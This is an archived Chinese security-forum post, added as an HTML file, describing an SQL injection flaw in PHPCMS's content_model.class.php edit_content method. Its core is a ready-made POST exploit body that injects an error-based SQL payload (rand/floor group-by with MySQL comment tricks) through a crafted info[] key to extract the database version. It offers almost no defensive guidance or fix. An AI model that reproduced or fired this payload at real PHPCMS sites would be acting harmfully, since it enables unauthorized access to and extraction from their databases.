@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>PHPCMS SQL注入漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>PHPCMS SQL注入漏洞</h1>
+
+<div class="meta">
+
+作者：合肥滨湖虎子
+
+<br>
+
+发布时间：2013-10-12 07:10:41
+
+<br>
+
+浏览：9957
+
+&nbsp;&nbsp;
+
+评论：92
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">PHPCMS SQL注入漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-10-12 07:10:41</span>
+<span class="meta_comments"><a href="articles-24534.html#comments">92</a></span>
+                        <span class="meta_author"><a href="members-profile-6328.html" title="合肥滨湖虎子" rel="author" class="article-meta-data"><i class="fa fa-user"></i>合肥滨湖虎子</a></span>
+                        <span class="meta_eyes">9957</span>
+                        <span class="meta_thumbs_up">9</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">edit_content方法位于： content_model.class.php<br>
+<br>
+ <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/1310120709dc56bc17b35a0f8d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/1310120709dc56bc17b35a0f8d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+代码如下：<br>
+<br>
+ <br>
+<br>
+//主表<br>
+&nbsp;&nbsp;$this-&gt;table_name = $this-&gt;db_tablepre.$model_tablename;<br>
+&nbsp;&nbsp;$this-&gt;update($systeminfo,array('id'=&gt;$id));<br>
+<br>
+&nbsp;&nbsp;//附属表<br>
+&nbsp;&nbsp;$this-&gt;table_name = $this-&gt;table_name.'_data';<br>
+&nbsp;&nbsp;$this-&gt;update($modelinfo,array('id'=&gt;$id));<br>
+&nbsp;&nbsp;$this-&gt;search_api($id,$inputinfo);<br>
+<br>
+ <br>
+<br>
+ <br>
+<br>
+=====================<br>
+<br>
+漏洞利用 ：POST提交：<br>
+<br>
+ <br>
+<br>
+dosubmit=1&amp;info[catid]=6&amp;info[`content` %3d1 where id%3d1 aNd (/*!50000select*/ 1 FROM (/*!50000select*/ count(*),concat(floor(rand(0)*2),(substring((/*!50000select*/ (version())),1,62)))a from information_schema.tables group by a)b); %23 ]=a&amp;id=53&amp;info<strike>[name]=b&amp;info<strike>[isunique]=s<br>
+<br>
+ <br>
+<br>
+ <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/1310120710a31c7ec19ee70731.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/1310120710a31c7ec19ee70731.jpg" class="size-full visible animated" width="480px"></a></div></strike></strike></div><strike><strike>
+</strike></strike></div><strike><strike>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6328.html"><span>合肥滨湖虎子</span></a><span class="posts">3篇文章</span><span class="posts">53篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/binhuhuzi/" target="_blank"></a><li><a href="http://weibo.com/binhuhuzi/" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/binhuhuzi/" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+</strike></strike>
+
+</body>
+
+</html>
